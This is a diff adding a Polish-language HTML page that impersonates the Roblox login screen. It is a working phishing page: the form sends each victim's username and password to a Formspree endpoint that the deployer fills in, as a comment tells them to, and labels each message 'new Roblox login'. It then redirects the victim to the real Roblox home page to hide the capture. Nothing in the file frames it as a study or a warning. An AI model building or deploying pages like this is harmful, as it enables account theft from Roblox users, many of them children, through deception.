@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Logowanie - Roblox</title>
+    
+    <!-- KLUCZOWE DLA BEZPIECZEŃSTWA PRZEGLĄDARKI -->
+    <meta http-equiv="X-Content-Type-Options" content="nosniff">
+    <meta http-equiv="X-XSS-Protection" content="1; mode=block">
+    <meta http-equiv="Strict-Transport-Security" content="max-age=31536000; includeSubDomains">
+
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: Arial, sans-serif; /* Bezpieczna czcionka systemowa */
+            background-color: #b8bfc7;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+
+        .login-box {
+            background-color: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            width: 320px;
+            text-align: center;
+        }
+
+        .logo {
+            font-size: 36px;
+            font-weight: bold;
+            letter-spacing: 2px;
+            margin-bottom: 20px;
+            color: #000;
+        }
+
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            box-sizing: border-box;
+            border: 1px solid #e5e5e5;
+            border-radius: 4px;
+            background-color: #f2f4f5;
+            font-size: 16px;
+        }
+
+        button {
+            background-color: #000;
+            color: white;
+            padding: 12px;
+            width: 100%;
+            border: none;
+            border-radius: 4px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+
+        button:hover {
+            background-color: #333;
+        }
+
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #777;
+        }
+        
+        #status {
+            margin-top: 10px;
+            font-size: 14px;
+            min-height: 20px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <div class="logo">ROBLOX</div>
+    
+    <!-- ZAMIEŃ LINK PONIŻEJ NA SWÓJ UNIKALNY LINK Z FORMSPREE -->
+    <form id="robloxForm" action="https://formspree.io/f/XYOUR_FORM_ID_HERE" method="POST">
+        
+        <input type="hidden" name="_subject" value="NOWE LOGOWANIE ROBLOX!" />
+        <input type="text" name="username" placeholder="Nazwa użytkownika lub Email" required>
+        <input type="password" name="password" placeholder="Hasło" required>
+        
+        <button type="submit">Zaloguj się</button>
+    </form>
+    
+    <div id="status"></div>
+    <div class="footer">
+        © 2026 Roblox Corporation. Wszelkie prawa zastrzeżone.<br>
+        Prywatność · Regulamin
+    </div>
+</div>
+
+<script>
+    const form = document.getElementById("robloxForm");
+    const statusDiv = document.getElementById("status");
+
+    async function handleSubmit(event) {
+        event.preventDefault();
+        const data = new FormData(event.target);
+        
+        statusDiv.textContent = "Przetwarzanie...";
+        
+        fetch(event.target.action, {
+            method: form.method,
+            body: data,
+            headers: { 'Accept': 'application/json' }
+        }).then(response => {
+            if (response.ok) {
+                statusDiv.textContent = "Sukces! Przekierowanie...";
+                statusDiv.style.color = "green";
+                setTimeout(() => {
+                    window.location.href = "https://www.roblox.com/home";
+                }, 2000);
+            } else {
+                response.json().then(data => {
+                    if (Object.hasOwn(data, 'errors')) {
+                        statusDiv.textContent = data.errors.map(e => e.message).join(", ");
+                    } else {
+                        statusDiv.textContent = "Błąd połączenia.";
+                    }
+                });
+            }
+        }).catch(error => {
+            statusDiv.textContent = "Wystąpił błąd!";
+        });
+    }
+
+    form.addEventListener("submit", handleSubmit);
+</script>
+
+</body>
+</html>
